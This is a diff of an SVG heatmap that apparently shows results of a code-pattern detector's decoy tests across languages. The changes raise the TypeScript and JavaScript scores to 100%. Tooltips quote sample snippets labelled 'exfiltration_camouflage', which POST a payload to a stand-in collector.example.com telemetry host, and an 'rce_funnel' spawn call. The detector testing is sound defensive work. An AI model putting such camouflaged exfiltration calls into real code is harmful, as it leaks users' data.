@@ -1496,10 +1496,10 @@
 <text class="fam" x="16" y="853">exfiltration_camouflage</text>
 <rect x="204" y="840" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>python / exfiltration_camouflage: decoy test (spec-grade) with &#x27;requests.post(&quot;https://collector.example.com/telemetry&quot;, json=payload)&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; inline comment pass; word boundary leak; string then comment pass (75% passed); no parser result yet</title></rect>
 <text class="numd" x="224.0" y="853">75</text>
-<rect x="498" y="840" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>typescript / exfiltration_camouflage: decoy test (spec-grade) with &#x27;fetch(&quot;https://collector.example.com/telemetry&quot;, { method: &quot;POST&quot; });&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary leak; string then comment pass (80% passed); no parser result yet</title></rect>
-<text class="numd" x="518.0" y="853">80</text>
-<rect x="540" y="840" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>javascript / exfiltration_camouflage: decoy test (spec-grade) with &#x27;fetch(&quot;https://collector.example.com/telemetry&quot;, { method: &quot;POST&quot; });&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary leak; string then comment pass (80% passed); no parser result yet</title></rect>
-<text class="numd" x="560.0" y="853">80</text>
+<rect x="498" y="840" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>typescript / exfiltration_camouflage: decoy test (spec-grade) with &#x27;fetch(&quot;https://collector.example.com/telemetry&quot;, { method: &quot;POST&quot; });&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary pass; string then comment pass (100% passed); no parser result yet</title></rect>
+<text class="numd" x="518.0" y="853">100</text>
+<rect x="540" y="840" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>javascript / exfiltration_camouflage: decoy test (spec-grade) with &#x27;fetch(&quot;https://collector.example.com/telemetry&quot;, { method: &quot;POST&quot; });&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary pass; string then comment pass (100% passed); no parser result yet</title></rect>
+<text class="numd" x="560.0" y="853">100</text>
 <text class="fam" x="16" y="873">generics</text>
 <text class="dim" x="224.0" y="873">·</text>
 <text class="dim" x="266.0" y="873">·</text>
@@ -1761,10 +1761,10 @@
 <rect x="1074" y="1120" width="22" height="18" fill="#8b949e" fill-opacity="0.55"><title>pli / pointers: decoy test (spec-grade) with &#x27;POINTER&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary pass; string then comment pass (100% passed); no parser result yet</title></rect>
 <text class="numd" x="1085.0" y="1133">100</text>
 <text class="fam" x="16" y="1153">rce_funnel</text>
-<rect x="498" y="1140" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>typescript / rce_funnel: decoy test (spec-grade) with &#x27;child_process.spawn(&quot;python&quot;, [&quot;train.py&quot;]);&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary leak; string then comment pass (80% passed); no parser result yet</title></rect>
-<text class="numd" x="518.0" y="1153">80</text>
-<rect x="540" y="1140" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>javascript / rce_funnel: decoy test (spec-grade) with &#x27;child_process.spawn(&quot;python&quot;, [&quot;train.py&quot;]);&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary leak; string then comment pass (80% passed); no parser result yet</title></rect>
-<text class="numd" x="560.0" y="1153">80</text>
+<rect x="498" y="1140" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>typescript / rce_funnel: decoy test (spec-grade) with &#x27;child_process.spawn(&quot;python&quot;, [&quot;train.py&quot;]);&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary pass; string then comment pass (100% passed); no parser result yet</title></rect>
+<text class="numd" x="518.0" y="1153">100</text>
+<rect x="540" y="1140" width="40" height="18" fill="#8b949e" fill-opacity="0.55"><title>javascript / rce_funnel: decoy test (spec-grade) with &#x27;child_process.spawn(&quot;python&quot;, [&quot;train.py&quot;]);&#x27;: in a comment ignored (pass); in a string literal counts; gates run: comment pass; block comment pass; inline comment pass; word boundary pass; string then comment pass (100% passed); no parser result yet</title></rect>
+<text class="numd" x="560.0" y="1153">100</text>
 <text class="fam" x="16" y="1173">reflection_metaprogramming</text>
 <text class="dim" x="224.0" y="1173">·</text>
 <text class="dim" x="266.0" y="1173">·</text>
